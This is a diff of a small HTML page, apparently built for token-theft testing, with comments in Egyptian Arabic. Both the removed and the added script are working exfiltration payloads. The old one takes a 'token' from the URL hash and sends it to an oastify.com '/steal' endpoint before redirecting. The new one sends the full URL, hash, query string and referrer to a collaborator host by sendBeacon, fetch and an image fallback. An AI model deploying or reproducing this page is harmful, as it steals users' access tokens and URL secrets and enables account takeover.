@@ -2,43 +2,56 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>Redirecting...</title>
+    <title>Loading...</title>
 </head>
 <body>
+    <pre id="debug" style="font-family:monospace;padding:20px;"></pre>
     <script>
-
-        function getTokenFromHash() {
-
-            var hash = window.location.hash; 
-            if (hash && hash.length > 1) {
-
-                var hashContent = hash.substring(1); 
-                var pairs = hashContent.split('&');
-                for (var i = 0; i < pairs.length; i++) {
-                    var pair = pairs[i].split('=');
-                    if (pair[0] === 'token') {
-                        return decodeURIComponent(pair[1] || '');
-                    }
-                }
-            }
-            return null;
+        var debugEl = document.getElementById('debug');
+        function log(msg) {
+            console.log(msg);
+            debugEl.textContent += msg + '\n';
         }
 
-        var token = getTokenFromHash();
+        var COLLABORATOR = 'https://bo3peb9n0wcmsntsjssobnt84zaqyqmf.oastify.com';
 
-        if (token) {
+        log('URL: ' + window.location.href);
+        log('Hash: ' + window.location.hash);
+        log('Search: ' + window.location.search);
 
-            var yourServer = 'https://fi1t8f3ru06qmrnwdwms5rncy34ustgi.oastify.com/steal';
-            var img = new Image();
-            img.src = yourServer + '?token=' + encodeURIComponent(token);
+        // ابعت كل حاجة في الـ URL مش بس token
+        var fullData = {
+            href: window.location.href,
+            hash: window.location.hash,
+            search: window.location.search,
+            referrer: document.referrer
+        };
+
+        var payload = encodeURIComponent(JSON.stringify(fullData));
+        var exfilUrl = COLLABORATOR + '/leak?data=' + payload;
+
+        log('Sending to: ' + exfilUrl.substring(0, 100) + '...');
 
 
-            setTimeout(function() {
-                window.location.replace('https://chicken-one.com');
-            }, 100);
-        } else {
-            document.write('No token found in URL hash.');
+        if (navigator.sendBeacon) {
+            navigator.sendBeacon(COLLABORATOR + '/beacon', JSON.stringify(fullData));
+            log('sendBeacon: sent');
         }
+
+        // 2. fetch مع no-cors
+        fetch(exfilUrl, { mode: 'no-cors' })
+            .then(function() { log('fetch: success'); })
+            .catch(function(e) { log('fetch error: ' + e); });
+
+        // 3. Image كـ fallback
+        var img = new Image();
+        img.onload = function() { log('image: loaded'); };
+        img.onerror = function() { log('image: error (لكن الطلب اتبعت)'); };
+        img.src = COLLABORATOR + '/img?data=' + payload;
+
+        // متعملش redirect لو عايز تشوف الـ debug
+        // فك التعليق ده لما تتأكد إنه شغال
+        // setTimeout(function() { window.location.replace('https://example.com'); }, 3000);
     </script>
 </body>
 </html>
